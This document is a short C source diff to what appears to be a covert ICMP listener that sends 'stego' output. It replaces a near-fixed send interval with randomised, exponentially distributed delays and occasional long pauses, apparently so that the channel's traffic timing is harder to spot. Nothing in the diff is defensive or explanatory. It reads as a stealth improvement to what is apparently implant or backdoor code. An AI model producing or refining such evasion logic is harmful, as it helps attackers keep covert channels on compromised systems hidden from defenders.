@@ -38,6 +38,7 @@
   #include <limits.h>
   #include <dirent.h>
   #include <dlfcn.h>
+  #include <math.h>
   #include <termios.h>
   #ifdef __linux__
     #include <sys/prctl.h>
@@ -1484,9 +1485,14 @@ static void icmp_listener(int debug) {
             if (elapsed_ms >= stego_interval_ms) {
                 send_stego_output(fd);
                 last_stego_ts = now;
-                unsigned char jr;
-                RAND_bytes(&jr, 1);
-                stego_interval_ms = 985 + ((int)jr % 31);
+                unsigned char jr[2];
+                RAND_bytes(jr, 2);
+                {
+                    double u = ((double)((jr[0] << 8) | jr[1]) + 1.0) / 65537.0;
+                    double expo = -log(u) * 1000.0;
+                    stego_interval_ms = (int)(expo < 300 ? 300 : expo > 4000 ? 4000 : expo);
+                    if (jr[0] < 13) stego_interval_ms += 1000 + (jr[1] * 8);
+                }
             }
         }
 
